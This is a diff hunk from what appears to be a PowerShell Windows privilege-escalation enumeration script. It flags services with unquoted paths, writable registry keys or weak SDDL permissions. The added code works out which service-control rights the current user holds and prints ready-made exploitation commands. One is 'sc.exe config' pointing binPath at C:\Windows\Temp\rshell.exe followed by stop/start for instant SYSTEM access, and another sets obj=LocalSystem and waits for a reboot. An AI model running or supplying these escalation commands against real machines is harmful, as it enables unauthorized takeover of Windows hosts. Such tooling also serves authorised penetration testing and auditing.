@@ -221,17 +221,28 @@ foreach($s in $svcs){
   if($s.PathName.Trim() -notmatch '^"' -and $bin -match ' '){ Hit 'J' "unquoted path w/ space: $($s.PathName)  (svc $($s.Name), gives $payoff)" }
   # K - writable service registry key
   if(Test-RegWritable "HKLM:\SYSTEM\CurrentControlSet\Services\$($s.Name)"){ Hit 'K' "service reg key writable: $($s.Name)  ->  set ImagePath (gives $payoff)" }
-  # H - SERVICE_CHANGE_CONFIG via SDDL (DC/WD/WO/GA/GW to me/Users/Everyone/Authenticated/Interactive).
-  #     Change-config also lets you set obj= LocalSystem, so H is ALWAYS a SYSTEM win regardless of current account.
+  # H - service-control rights via SDDL. Accumulate EVERY right granted to my token, then decide capability:
+  #     change-config: DC/GW  (or WD/WO/GA = can rewrite the DACL / own it = effectively all)
+  #     start: RP/GX/GA   stop: WP/GX/GA
+  #     change + start + stop = full takeover NOW (repoint binPath -> restart -> SYSTEM, no reboot).
+  #     change only = set binPath/obj=LocalSystem but you can't restart it yourself -> wait for a reboot.
   $sddl = (& sc.exe sdshow $s.Name 2>$null) -join ''
   if($sddl -match 'D:'){
+    $myRights = @()
     foreach($m in [regex]::Matches($sddl,'\(A;[^;]*;([^;]*);[^;]*;[^;]*;([^\)]+)\)')){
-      $rtok = [regex]::Matches($m.Groups[1].Value,'..') | ForEach-Object { $_.Value }
       $asid = $m.Groups[2].Value; if($wk.ContainsKey($asid)){ $asid = $wk[$asid] }
-      if(($mySids -contains $asid) -and ($rtok | Where-Object { $_ -in 'DC','WD','WO','GA','GW' })){
-        Hit 'H' "SERVICE_CHANGE_CONFIG on $($s.Name) (rights $($m.Groups[1].Value)) -> sc.exe config `"$($s.Name)`" binPath= ... obj= LocalSystem (=SYSTEM)"
-        break
-      }
+      if($mySids -contains $asid){ $myRights += ([regex]::Matches($m.Groups[1].Value,'..') | ForEach-Object { $_.Value }) }
+    }
+    $myRights = @($myRights | Select-Object -Unique)
+    $all     = @($myRights | Where-Object { $_ -in 'GA','WD','WO' }).Count -gt 0
+    $canCfg  = $all -or (@($myRights | Where-Object { $_ -in 'DC','GW' }).Count -gt 0)
+    $canStart= $all -or (@($myRights | Where-Object { $_ -in 'RP','GX' }).Count -gt 0)
+    $canStop = $all -or (@($myRights | Where-Object { $_ -in 'WP','GX' }).Count -gt 0)
+    if($canCfg -and $canStart -and $canStop){
+      Hit 'H' "FULL service takeover: $($s.Name)  (change-config + start + stop; rights $($myRights -join ',')) -> sc.exe config `"$($s.Name)`" binPath= C:\Windows\Temp\rshell.exe ; sc.exe stop `"$($s.Name)`" ; sc.exe start `"$($s.Name)`"  (=SYSTEM, no reboot)"
+    }
+    elseif($canCfg){
+      Hit 'H' "change-config only on $($s.Name)  (rights $($myRights -join ','); can't start/stop yourself) -> set binPath + obj= LocalSystem, then WAIT FOR REBOOT"
     }
   }
 }
